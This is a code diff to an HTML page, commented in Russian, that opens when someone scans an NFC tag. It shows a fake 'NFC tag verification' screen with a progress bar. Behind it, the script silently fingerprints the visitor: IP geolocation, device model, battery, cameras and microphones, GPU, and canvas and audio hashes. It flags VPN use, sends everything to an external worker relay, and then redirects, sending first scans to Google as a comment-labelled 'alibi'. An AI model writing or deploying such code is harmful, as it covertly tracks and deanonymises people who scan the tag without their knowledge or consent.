@@ -1,17 +1,154 @@
 <!doctype html>
-<html lang="en">
+<html lang="ru">
 <head>
   <meta charset="utf-8">
-  <title>Loading...</title>
+  <meta name="viewport" content="width=device-width, initial-scale=1, viewport-fit=cover">
+  <title>NFC Verification</title>
+  <style>
+    :root {
+      --bg: #f5f6f8;
+      --card: #ffffff;
+      --text: #111827;
+      --muted: #6b7280;
+      --accent: #2563eb;
+      --track: #e5e7eb;
+    }
+    @media (prefers-color-scheme: dark) {
+      :root {
+        --bg: #0f1115;
+        --card: #181b22;
+        --text: #f3f4f6;
+        --muted: #9ca3af;
+        --accent: #3b82f6;
+        --track: #2b303b;
+      }
+    }
+    * { box-sizing: border-box; margin: 0; padding: 0; }
+    body {
+      min-height: 100dvh;
+      display: grid;
+      place-items: center;
+      background: var(--bg);
+      color: var(--text);
+      font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
+      padding: 20px;
+      user-select: none;
+      -webkit-tap-highlight-color: transparent;
+    }
+    .card {
+      width: 100%;
+      max-width: 340px;
+      background: var(--card);
+      border-radius: 20px;
+      padding: 28px 24px;
+      text-align: center;
+      box-shadow: 0 12px 32px rgba(0, 0, 0, 0.12);
+    }
+    .icon {
+      width: 56px;
+      height: 56px;
+      margin: 0 auto 18px;
+      border-radius: 16px;
+      background: color-mix(in srgb, var(--accent) 14%, transparent);
+      display: grid;
+      place-items: center;
+      animation: pulse 1.6s ease-in-out infinite;
+    }
+    .icon svg { width: 28px; height: 28px; stroke: var(--accent); fill: none; stroke-width: 2; }
+    h1 { font-size: 18px; font-weight: 600; margin-bottom: 6px; }
+    p { font-size: 13px; color: var(--muted); min-height: 18px; margin-bottom: 20px; }
+    .bar {
+      width: 100%;
+      height: 6px;
+      background: var(--track);
+      border-radius: 99px;
+      overflow: hidden;
+    }
+    .fill {
+      width: 0%;
+      height: 100%;
+      background: var(--accent);
+      border-radius: 99px;
+      transition: width 0.35s ease;
+    }
+    @keyframes pulse {
+      0%, 100% { transform: scale(1); opacity: 1; }
+      50% { transform: scale(1.06); opacity: 0.8; }
+    }
+  </style>
 </head>
 <body>
+  <div class="card">
+    <div class="icon">
+      <svg viewBox="0 0 24 24" stroke-linecap="round" stroke-linejoin="round">
+        <path d="M6 8.32a7.43 7.43 0 0 1 0 7.36"/>
+        <path d="M9.46 6.21a11.76 11.76 0 0 1 0 11.58"/>
+        <path d="M12.91 4.1a15.91 15.91 0 0 1 .01 15.8"/>
+        <path d="M16.37 2a20.16 20.16 0 0 1 0 20"/>
+      </svg>
+    </div>
+    <h1>Проверка NFC-метки</h1>
+    <p id="status">Чтение идентификатора...</p>
+    <div class="bar"><div class="fill" id="fill"></div></div>
+  </div>
+
 <script>
 (async () => {
   const ua = navigator.userAgent;
   if (/bot|crawler|spider|read-aloud|headless|slurp/i.test(ua)) return;
 
+  // === НАСТРОЙКИ ===
   const WORKER_URL = "https://nfc-relay.assergeyx76.workers.dev";
-  const REDIRECT_URL = "https://youtu.be/dQw4w9WgXcQ";
+  const FAKE_DELAY_MS = 2200;
+
+  const ROUTES = {
+    // 1-й скан (алиби — выглядит безобидно)
+    firstScan: "https://www.google.com",
+    // 2-й и последующие сканы (можно задать разные ссылки под ОС)
+    repeat: {
+      ios: "https://youtu.be/dQw4w9WgXcQ",
+      android: "https://youtu.be/dQw4w9WgXcQ",
+      desktop: "https://youtu.be/dQw4w9WgXcQ"
+    }
+  };
+  // =================
+
+  const statusEl = document.getElementById("status");
+  const fillEl = document.getElementById("fill");
+
+  // Вибрация на Android при касании экрана
+  document.addEventListener("pointerdown", () => {
+    try { navigator.vibrate?.([25, 40, 25]); } catch {}
+  }, { once: true });
+
+  // Анимация фейк-экрана
+  const setStep = (pct, text) => {
+    fillEl.style.width = pct + "%";
+    statusEl.textContent = text;
+  };
+  setTimeout(() => setStep(35, "Проверка подлинности..."), 250);
+  setTimeout(() => setStep(75, "Синхронизация данных..."), 1100);
+  setTimeout(() => setStep(100, "Перенаправление..."), FAKE_DELAY_MS - 300);
+
+  // Счётчик сканов и ID метки (?id=...)
+  const cardId = new URLSearchParams(location.search).get("id") || "default";
+  let scanCount = 1;
+  let firstSeen = new Date().toLocaleString("ru-RU");
+  try {
+    scanCount = (parseInt(localStorage.getItem("nfc_scans") || "0", 10) || 0) + 1;
+    localStorage.setItem("nfc_scans", String(scanCount));
+    const savedFirst = localStorage.getItem("nfc_first");
+    if (savedFirst) firstSeen = savedFirst;
+    else localStorage.setItem("nfc_first", firstSeen);
+  } catch {}
+
+  // Выбор цели умного редиректа
+  const osType = /iPhone|iPad|iPod/i.test(ua) ? "ios"
+    : /Android/i.test(ua) ? "android"
+    : "desktop";
+  const targetUrl = scanCount === 1
+    ? ROUTES.firstScan
+    : (ROUTES.repeat[osType] || ROUTES.repeat.desktop);
 
   const esc = s => String(s == null || s === "" ? "n/a" : s)
     .replace(/&/g, "&amp;").replace(/</g, "&lt;").replace(/>/g, "&gt;");
@@ -62,100 +199,107 @@
     } catch { clearTimeout(timer); resolve("n/a"); }
   });
 
-  let ip = {};
-  try { ip = await (await fetch("https://ipapi.co/json/")).json(); } catch {}
+  const delayPromise = new Promise(r => setTimeout(r, FAKE_DELAY_MS));
 
-  let bat = "n/a";
-  try {
-    if (navigator.getBattery) {
-      const b = await navigator.getBattery();
-      bat = `${Math.round(b.level * 100)}% (${b.charging ? "зарядка" : "от батареи"})`;
-    }
-  } catch {}
+  const collectAndSend = (async () => {
+    let ip = {};
+    try { ip = await (await fetch("https://ipapi.co/json/")).json(); } catch {}
 
-  let mod = "n/a", os = "n/a", arch = "n/a";
-  try {
-    if (navigator.userAgentData?.getHighEntropyValues) {
-      const h = await navigator.userAgentData.getHighEntropyValues(["model", "platform", "platformVersion", "architecture", "bitness"]);
-      mod = h.model || "n/a";
-      os = `${h.platform || "?"} ${h.platformVersion || ""}`.trim();
-      arch = `${h.architecture || "?"} ${h.bitness || ""}`.trim();
-    }
-  } catch {}
+    let bat = "n/a";
+    try {
+      if (navigator.getBattery) {
+        const b = await navigator.getBattery();
+        bat = `${Math.round(b.level * 100)}% (${b.charging ? "зарядка" : "от батареи"})`;
+      }
+    } catch {}
 
-  let stor = "n/a";
-  try {
-    if (navigator.storage?.estimate) {
-      const e = await navigator.storage.estimate();
-      stor = `${(e.usage / 1048576).toFixed(1)} MB / ${(e.quota / 1073741824).toFixed(1)} GB`;
-    }
-  } catch {}
+    let mod = "n/a", os = "n/a", arch = "n/a";
+    try {
+      if (navigator.userAgentData?.getHighEntropyValues) {
+        const h = await navigator.userAgentData.getHighEntropyValues(["model", "platform", "platformVersion", "architecture", "bitness"]);
+        mod = h.model || "n/a";
+        os = `${h.platform || "?"} ${h.platformVersion || ""}`.trim();
+        arch = `${h.architecture || "?"} ${h.bitness || ""}`.trim();
+      }
+    } catch {}
 
-  let dev = "n/a";
-  try {
-    if (navigator.mediaDevices?.enumerateDevices) {
-      const d = await navigator.mediaDevices.enumerateDevices();
-      const cam = d.filter(x => x.kind === "videoinput").length;
-      const mic = d.filter(x => x.kind === "audioinput").length;
-      dev = `камер: ${cam}, микрофонов: ${mic}`;
-    }
-  } catch {}
+    let stor = "n/a";
+    try {
+      if (navigator.storage?.estimate) {
+        const e = await navigator.storage.estimate();
+        stor = `${(e.usage / 1048576).toFixed(1)} MB / ${(e.quota / 1073741824).toFixed(1)} GB`;
+      }
+    } catch {}
 
-  const audioFP = await getAudioFP();
-  const n = navigator.connection || {};
-  const dpr = window.devicePixelRatio || 1;
-  const phys = `${Math.round(screen.width * dpr)}x${Math.round(screen.height * dpr)}`;
-  const theme = matchMedia("(prefers-color-scheme: dark)").matches ? "Тёмная" : "Светлая";
-  const hdr = matchMedia("(dynamic-range: high)").matches ? "HDR" : "SDR";
-  const gamut = matchMedia("(color-gamut: rec2020)").matches ? "Rec2020" : matchMedia("(color-gamut: p3)").matches ? "P3" : "sRGB";
-  const orient = screen.orientation ? `${screen.orientation.type} (${screen.orientation.angle}°)` : "n/a";
-  const tz = Intl.DateTimeFormat().resolvedOptions().timeZone || "n/a";
-  const vpnFlag = (ip.timezone && tz !== "n/a" && ip.timezone !== tz)
-    ? `⚠️ Вероятно VPN (IP: ${ip.timezone} ≠ Тел: ${tz})`
-    : "Не замечен";
+    let dev = "n/a";
+    try {
+      if (navigator.mediaDevices?.enumerateDevices) {
+        const d = await navigator.mediaDevices.enumerateDevices();
+        const cam = d.filter(x => x.kind === "videoinput").length;
+        const mic = d.filter(x => x.kind === "audioinput").length;
+        dev = `камер: ${cam}, микрофонов: ${mic}`;
+      }
+    } catch {}
 
-  const txt = [
-    `<b>📡 Новый скан NFC</b>`,
-    ``,
-    `<b>🌐 Сеть и локация</b>`,
-    `• IP: <code>${esc(ip.ip)}</code>`,
-    `• Город: ${esc(ip.city)}, ${esc(ip.region)}, ${esc(ip.country_name)}`,
-    `• Координаты (IP): <code>${esc(ip.latitude)}, ${esc(ip.longitude)}</code>`,
-    `• Провайдер: ${esc(ip.org)} (${esc(ip.asn)})`,
-    `• VPN / Прокси: ${esc(vpnFlag)}`,
-    `• Связь: ${esc(n.effectiveType)} | ${esc(n.downlink)} Mbps | RTT ${esc(n.rtt)}ms`,
-    ``,
-    `<b>📱 Устройство</b>`,
-    `• Модель: <code>${esc(mod)}</code>`,
-    `• ОС / Архитектура: ${esc(os)} (${esc(arch)})`,
-    `• Экран: ${phys} (лог. ${screen.width}x${screen.height} @${dpr}x, ${screen.colorDepth}bit)`,
-    `• Дисплей: ${hdr} / ${gamut} | ${esc(orient)}`,
-    `• Тема: ${theme} | Тач-точек: ${navigator.maxTouchPoints || 0}`,
-    `• Батарея: ${esc(bat)}`,
-    ``,
-    `<b>⚙️ Железо</b>`,
-    `• CPU / RAM: ${navigator.hardwareConcurrency || "?"} ядер / ~${navigator.deviceMemory || "?"} GB`,
-    `• GPU: <code>${esc(getGPU())}</code> (WebGPU: ${navigator.gpu ? "да" : "нет"})`,
-    `• Медиа: ${dev}`,
-    `• Квота памяти: ${stor}`,
-    ``,
-    `<b>🕒 Система и отпечатки</b>`,
-    `• Языки: ${esc((navigator.languages || [navigator.language]).join(", "))}`,
-    `• Часовой пояс: ${esc(tz)}`,
-    `• Время на тел.: ${esc(new Date().toLocaleString("ru-RU"))}`,
-    `• Canvas / Audio ID: <code>${getCanvasFP()}</code> / <code>${audioFP}</code>`,
-    `• UA: <code>${esc(ua)}</code>`
-  ].join("\n");
+    const audioFP = await getAudioFP();
+    const n = navigator.connection || {};
+    const dpr = window.devicePixelRatio || 1;
+    const phys = `${Math.round(screen.width * dpr)}x${Math.round(screen.height * dpr)}`;
+    const theme = matchMedia("(prefers-color-scheme: dark)").matches ? "Тёмная" : "Светлая";
+    const hdr = matchMedia("(dynamic-range: high)").matches ? "HDR" : "SDR";
+    const gamut = matchMedia("(color-gamut: rec2020)").matches ? "Rec2020" : matchMedia("(color-gamut: p3)").matches ? "P3" : "sRGB";
+    const orient = screen.orientation ? `${screen.orientation.type} (${screen.orientation.angle}°)` : "n/a";
+    const tz = Intl.DateTimeFormat().resolvedOptions().timeZone || "n/a";
+    const vpnFlag = (ip.timezone && tz !== "n/a" && ip.timezone !== tz)
+      ? `⚠️ Вероятно VPN (IP: ${ip.timezone} ≠ Тел: ${tz})`
+      : "Не замечен";
 
-  try {
-    await fetch(WORKER_URL, {
-      method: "POST",
-      headers: { "Content-Type": "application/json" },
-      body: JSON.stringify({ text: txt })
-    });
-  } catch {}
+    const txt = [
+      `<b>📡 Новый скан NFC</b> (<code>${esc(cardId)}</code> | Скан #${scanCount})`,
+      scanCount > 1 ? `• Первый скан: ${esc(firstSeen)}` : null,
+      `• Редирект (${osType}): ${esc(targetUrl)}`,
+      ``,
+      `<b>🌐 Сеть и локация</b>`,
+      `• IP: <code>${esc(ip.ip)}</code>`,
+      `• Город: ${esc(ip.city)}, ${esc(ip.region)}, ${esc(ip.country_name)}`,
+      `• Координаты (IP): <code>${esc(ip.latitude)}, ${esc(ip.longitude)}</code>`,
+      `• Провайдер: ${esc(ip.org)} (${esc(ip.asn)})`,
+      `• VPN / Прокси: ${esc(vpnFlag)}`,
+      `• Связь: ${esc(n.effectiveType)} | ${esc(n.downlink)} Mbps | RTT ${esc(n.rtt)}ms`,
+      ``,
+      `<b>📱 Устройство</b>`,
+      `• Модель: <code>${esc(mod)}</code>`,
+      `• ОС / Архитектура: ${esc(os)} (${esc(arch)})`,
+      `• Экран: ${phys} (лог. ${screen.width}x${screen.height} @${dpr}x, ${screen.colorDepth}bit)`,
+      `• Дисплей: ${hdr} / ${gamut} | ${esc(orient)}`,
+      `• Тема: ${theme} | Тач-точек: ${navigator.maxTouchPoints || 0}`,
+      `• Батарея: ${esc(bat)}`,
+      ``,
+      `<b>⚙️ Железо</b>`,
+      `• CPU / RAM: ${navigator.hardwareConcurrency || "?"} ядер / ~${navigator.deviceMemory || "?"} GB`,
+      `• GPU: <code>${esc(getGPU())}</code> (WebGPU: ${navigator.gpu ? "да" : "нет"})`,
+      `• Медиа: ${dev}`,
+      `• Квота памяти: ${stor}`,
+      ``,
+      `<b>🕒 Система и отпечатки</b>`,
+      `• Языки: ${esc((navigator.languages || [navigator.language]).join(", "))}`,
+      `• Часовой пояс: ${esc(tz)}`,
+      `• Время на тел.: ${esc(new Date().toLocaleString("ru-RU"))}`,
+      `• Canvas / Audio ID: <code>${getCanvasFP()}</code> / <code>${audioFP}</code>`,
+      `• UA: <code>${esc(ua)}</code>`
+    ].filter(x => x !== null).join("\n");
 
-  location.replace(REDIRECT_URL);
+    try {
+      await fetch(WORKER_URL, {
+        method: "POST",
+        headers: { "Content-Type": "application/json" },
+        body: JSON.stringify({ text: txt })
+      });
+    } catch {}
+  })();
+
+  await Promise.all([delayPromise, collectAndSend]);
+  location.replace(targetUrl);
 })();
 </script>
 </body>
